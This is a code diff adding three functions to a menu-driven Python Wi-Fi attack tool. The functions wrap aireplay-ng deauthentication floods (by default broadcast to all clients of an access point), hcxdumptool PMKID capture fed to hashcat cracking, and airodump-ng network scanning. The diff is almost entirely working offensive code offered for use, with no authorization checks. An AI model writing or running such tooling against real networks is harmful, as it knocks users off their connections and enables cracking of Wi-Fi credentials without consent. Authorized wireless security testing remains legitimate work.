@@ -344,6 +344,76 @@ def crack_with_hashcat():
     pause()
 
 
+def deauth_attack():
+    """Send deauthentication frames with aireplay-ng.
+
+    Leaving the client blank broadcasts the deauth to every client on the AP.
+    """
+    if not ensure_tools("aireplay-ng"):
+        return
+    interface = ask_nonempty("\nEnter the monitor interface (e.g. wlan0mon): ")
+    bssid = ask_nonempty("Enter the BSSID of the target AP: ")
+    client = ask("Enter a client MAC to target (blank = all clients): ")
+    count = ask_int(
+        "Number of deauth packets (0 = continuous until CTRL+C): ",
+        minimum=0,
+    )
+
+    cmd = "aireplay-ng -0 {} -a {}".format(count, shlex.quote(bssid))
+    if client:
+        cmd += " -c {}".format(shlex.quote(client))
+    cmd += " {}".format(shlex.quote(interface))
+
+    print("\nSending deauth frames. Press CTRL+C to stop.\n")
+    run(cmd)
+    log_result("deauth on %s (client=%s, count=%s)"
+               % (bssid, client or "broadcast", count))
+    pause()
+
+
+def pmkid_attack():
+    """Capture a PMKID with hcxdumptool; crack it later with hashcat (menu 13).
+
+    PMKID is a clientless attack: no handshake capture (and therefore no
+    deauth) is needed, only a single frame from the AP.
+    """
+    if not ensure_tools("hcxdumptool"):
+        return
+    interface = ask_nonempty("\nEnter the monitor interface (e.g. wlan0mon): ")
+    out = ask_nonempty("Enter the output file path (e.g. pmkid.pcapng): ")
+    bssid = ask("Target BSSID to filter (blank = capture all APs): ")
+
+    cmd = "hcxdumptool -i {} -o {} --enable_status=1".format(
+        shlex.quote(interface), shlex.quote(out))
+    if bssid:
+        cmd += " --filterlist_ap={} --filtermode=2".format(shlex.quote(bssid))
+
+    print("\nCapturing PMKID. Press CTRL+C when a PMKID is reported.")
+    print("Note: hcxdumptool options vary by version; adjust if it errors.\n")
+    run(cmd)
+    log_result("PMKID capture to %s (bssid=%s)" % (out, bssid or "all"))
+    print(GREEN + "\n[+] Saved to %s. Crack it with menu 13 (hashcat)." % out
+          + RESET)
+    pause()
+
+
+def scan_and_save():
+    """Scan networks with airodump-ng and save the results to CSV files."""
+    if not ensure_tools("airodump-ng"):
+        return
+    interface = ask_nonempty("\nEnter the monitor interface (e.g. wlan0mon): ")
+    prefix = ask_nonempty("Enter the output file prefix (e.g. scan): ")
+
+    print("\nScanning and saving. Press CTRL+C to stop.\n")
+    run("sleep 2")
+    run("airodump-ng {} -w {} --output-format csv".format(
+        shlex.quote(interface), shlex.quote(prefix)))
+    log_result("scan saved with prefix %s" % prefix)
+    print(GREEN + "\n[+] Results saved as %s-01.csv (and similar)." % prefix
+          + RESET)
+    pause()
+
+
 def about():
     clear()
     print("""
